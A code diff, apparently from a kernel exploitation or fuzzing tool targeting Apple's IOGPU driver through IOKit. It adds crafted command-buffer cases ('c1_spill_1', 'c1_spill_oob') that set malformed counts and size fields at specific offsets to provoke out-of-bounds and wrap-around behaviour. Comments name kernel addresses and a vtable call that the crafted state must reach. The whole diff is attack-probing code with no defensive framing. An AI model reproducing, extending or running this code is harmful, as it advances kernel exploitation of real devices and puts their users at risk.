@@ -1761,17 +1761,18 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                             }
                         }
                         if (subHitSz > 0) {
-                            const char *c2Names[24] = {
+                            const char *c2Names[26] = {
                                 "c2_cnt1", "c2_max1", "c2_oob10e", "c2_hi15",
                                 "c3_cnt1", "c3_oob10e", "c3_wrap2c", "c3_wrap30",
                                 "c3_res_oob", "c3_res_wrap",
                                 "c3_f252_1", "c3_f252_oob", "c6_nonzero", "c1_probe",
                                 "c6_sig_only", "c6_wait_zero", "c1_grid", "c1_grid_ext",
                                 "c7_nested_c1", "c7_nested_c1_grid", "c6_evport_0",
-                                "c6_wait_one", "c6_evport_oob", "c1_grid_res"
+                                "c6_wait_one", "c6_evport_oob", "c1_grid_res",
+                                "c1_spill_1", "c1_spill_oob"
                             };
                             uint8_t *cqTmpIn = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
-                            for (int ci = 0; ci < 24; ci++) {
+                            for (int ci = 0; ci < 26; ci++) {
                                 uint32_t qIdTmp = cqId;
                                 BOOL createdTmp = NO;
                                 if (cqTmpIn && cqHitSz >= 0x408) {
@@ -1805,7 +1806,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 } else if (ci == 12 || ci == 14 || ci == 15 || ci == 20 || ci == 21 || ci == 22) {
                                     ctype = 6U;
                                     dataBytes = 0x40U;
-                                } else if (ci == 13 || ci == 16 || ci == 17 || ci == 23) {
+                                } else if (ci == 13 || ci == 16 || ci == 17 || ci == 23 || ci == 24 || ci == 25) {
                                     ctype = 1U;
                                     dataBytes = 0x9a8U;
                                 } else if (ci == 18 || ci == 19) {
@@ -1875,7 +1876,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 } else if (ctype == 1U) {
                                     uint32_t one = 1U;
                                     memcpy(cmdData + 0x00, &one, 4);
-                                    if (ci == 16 || ci == 17 || ci == 23) {
+                                    if (ci == 16 || ci == 17 || ci == 23 || ci == 24 || ci == 25) {
                                         uint32_t noRes = 0xffffffffU;
                                         memcpy(cmdData + 0x24c, &noRes, 4);
                                         memcpy(cmdData + 0x254, &noRes, 4);
@@ -1883,17 +1884,29 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x640, &noRes, 4);
                                         uint32_t tgSz = 64U;
                                         memcpy(cmdData + 0x234, &tgSz, 4);
-                                        uint32_t dims[6] = { 1U, 1U, 1U, 1U, 1U, 1U };
+                                        // 0xfffffff0083b08f4 copies 0x60B from cmdData+0x818..0x878 into state+0x40..0x9f;
+                                        // [state+0x98] (cmdData+0x870) must be non-zero for vt+0x90 (0xfffffff0083b0ab8)
+                                        uint32_t dims[24] = {
+                                            64U, 64U, 1U, 1U,  1U, 1U, 1U, 1U,
+                                            1U,  1U,  1U, 1U,  1U, 1U, 1U, 1U,
+                                            1U,  1U,  1U, 1U,  8U, 8U, 1U, 1U
+                                        };
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
-                                        if (ci == 17 || ci == 23) {
+                                        if (ci == 17 || ci == 23 || ci == 24 || ci == 25) {
+                                            cmdData[0x240] |= 0x01U;
                                             cmdData[0x1b8] |= 0x01U;
                                             uint32_t sz1bc = 16U;
                                             memcpy(cmdData + 0x1bc, &sz1bc, 4);
-                                            uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
-                                            memcpy(cmdData + 0x1e0, grid3, sizeof(grid3));
-                                            uint32_t d1 = 1U;
-                                            memcpy(cmdData + 0x200, &d1, 4);
-                                            memcpy(cmdData + 0x230, &tgSz, 4);
+                                        }
+                                        if (ci == 24) {
+                                            uint32_t *c1Counts = (uint32_t *)(cmdData + 0xc8 + 0x34);
+                                            c1Counts[1] = 1U;
+                                        } else if (ci == 25) {
+                                            uint32_t f28 = 15U, f2c = 0x40000000U;
+                                            memcpy(cmdData + 0xc8 + 0x28, &f28, 4);
+                                            memcpy(cmdData + 0xc8 + 0x2c, &f2c, 4);
+                                            uint32_t *c1Counts = (uint32_t *)(cmdData + 0xc8 + 0x34);
+                                            c1Counts[15] = 0x10dU;
                                         }
                                     }
                                 } else if (ctype == 7U) {
@@ -1906,17 +1919,15 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     memcpy(cmdData + 0x638, &noRes, 4);
                                     memcpy(cmdData + 0x640, &noRes, 4);
                                     uint32_t tgSz = 64U;
-                                    uint32_t dims[6] = { 1U, 1U, 1U, 1U, 1U, 1U };
+                                    uint32_t dims[24] = {
+                                        64U, 64U, 1U, 1U,  1U, 1U, 1U, 1U,
+                                        1U,  1U,  1U, 1U,  1U, 1U, 1U, 1U,
+                                        1U,  1U,  1U, 1U,  8U, 8U, 1U, 1U
+                                    };
                                     if (ci == 19) {
                                         memcpy(cmdData + 0x234, &tgSz, 4);
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
-                                        cmdData[0x1b8] |= 0x01U;
-                                        uint32_t sz1bc = 16U;
-                                        memcpy(cmdData + 0x1bc, &sz1bc, 4);
-                                        uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
-                                        memcpy(cmdData + 0x1e0, grid3, sizeof(grid3));
-                                        memcpy(cmdData + 0x200, &one, 4);
-                                        memcpy(cmdData + 0x230, &tgSz, 4);
+                                        cmdData[0x240] |= 0x01U;
                                     }
                                     uint8_t *innerDesc = cmdData + 0x9a8U;
                                     uint32_t innerType = 1U;
@@ -1932,13 +1943,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     if (ci == 19) {
                                         memcpy(innerData + 0x234, &tgSz, 4);
                                         memcpy(innerData + 0x818, dims, sizeof(dims));
-                                        innerData[0x1b8] |= 0x01U;
-                                        uint32_t sz1bc = 16U;
-                                        memcpy(innerData + 0x1bc, &sz1bc, 4);
-                                        uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
-                                        memcpy(innerData + 0x1e0, grid3, sizeof(grid3));
-                                        memcpy(innerData + 0x200, &one, 4);
-                                        memcpy(innerData + 0x230, &tgSz, 4);
+                                        innerData[0x240] |= 0x01U;
                                     }
                                 }
                                 kEnd = totalBytes;
@@ -1948,7 +1953,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 kSeg[7] = kEnd;
                                 kSeg[8] = 0;
                                 kSeg[11] = 0;
-                                if ((ci == 8 || ci == 9 || ci == 11 || ci == 23) && resKr == KERN_SUCCESS && resId != 0) {
+                                if ((ci == 8 || ci == 9 || ci == 11 || ci == 23 || ci == 24 || ci == 25) && resKr == KERN_SUCCESS && resId != 0) {
                                     kSeg[11] = 1;
                                     uint8_t *rg = (uint8_t *)(kSeg + 12);
                                     uint32_t rId32 = resId;
@@ -1963,7 +1968,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 uint32_t oc25c = 1;
                                 uint64_t out25c = 0;
                                 kern_return_t r2c = io->callMethod(gpuConn, 25, sc25c, 4, cbIn, subHitSz, &out25c, &oc25c, NULL, NULL);
-                                usleep(6000);
+                                usleep(ctype == 6U ? 12000 : 6000);
                                 uint32_t newTail = 0;
                                 uint32_t nqSt0 = 0xffffffffU, nqSt1 = 0xffffffffU, nqSz0 = 0;
                                 uint64_t nqPos = 0;
